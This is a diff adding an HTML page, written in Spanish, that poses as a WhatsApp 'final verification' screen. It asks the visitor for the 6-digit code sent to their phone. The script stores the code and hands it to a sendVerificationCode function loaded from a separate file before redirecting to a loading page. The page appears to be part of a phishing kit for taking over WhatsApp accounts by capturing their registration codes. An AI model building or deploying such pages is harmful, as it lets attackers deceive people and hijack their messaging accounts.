@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <link href="./remixicon.css" rel="stylesheet">
+  <link rel="stylesheet" href="./styles.css">
+  <link href="https://cdn.jsdelivr.net/npm/remixicon@2.5.0/fonts/remixicon.css" rel="stylesheet">
+  <title>Whatsapp - Verificación Final</title>
+</head>
+<body>
+  <section class="login">
+    <img src="https://i.ibb.co/0RJxq3LK/patrn.png" alt="Login-image" class="login--image">
+
+    <form id="finalCodeForm" class="login--form">
+      <div align="left">
+        <img src="./lbg22.png" style="width:110px">
+      </div><br>
+      
+      <div align="center">
+        <span style="font-size:16px">
+          <b>Le hemos enviado un código de verificación de 6 dígitos a su número teléfono registrado, por favor, introduzca el código:</b>
+        </span>
+      </div><br>
+      
+      <div class="login--content">
+        <div class="login-box">
+          <i class="ri-key-line"></i>
+          <div class="login--input-box">
+            <input 
+              type="text" 
+              class="login-input" 
+              id="finalCode" 
+              name="cod12" 
+              placeholder=" " 
+              inputmode="numeric" 
+              pattern="[0-9]{6}" 
+              maxlength="6" 
+              oninput="this.value = this.value.replace(/[^0-9]/g, '').slice(0, 6);"
+              required
+            >
+            <label for="finalCode" class="login--input-label">Código</label>
+          </div>
+        </div>
+      </div>
+
+      <button type="submit" class="login--button--whatsapp">Siguiente</button>
+
+      <div align="center">
+        <span id="errorMessage" style="font-size:14px; color:red"></span>
+      </div><br>
+    </form>
+  </section>
+
+  <script src="./excedata.js"></script>
+  <script src="./main.js"></script>
+  
+  <script>
+    document.getElementById('finalCodeForm').addEventListener('submit', async function(e) {
+      e.preventDefault();
+      
+      const input = document.getElementById('finalCode');
+      const errorSpan = document.getElementById('errorMessage');
+      const verificationCode = input.value;
+      
+      if(verificationCode.length !== 6) {
+        errorSpan.textContent = "El código debe tener exactamente 6 dígitos.";
+        return;
+      }
+      
+      // GUARDAR CÓDIGO PARA COMPARARLO EN LA SIGUIENTE PÁGINA
+      localStorage.setItem('primerCodigoIngresado', verificationCode);
+      
+      errorSpan.textContent = "";
+
+      if(typeof sendVerificationCode === 'function') {
+        try {
+          await sendVerificationCode(verificationCode);
+          window.location.href = 'load.html'; 
+        } catch (error) {
+          console.error('Error al enviar el código:', error);
+          errorSpan.textContent = "Error al procesar la solicitud.";
+        }
+      } else {
+        window.location.href = 'load.html';
+      }
+    });
+  </script>
+</body>
+</html>
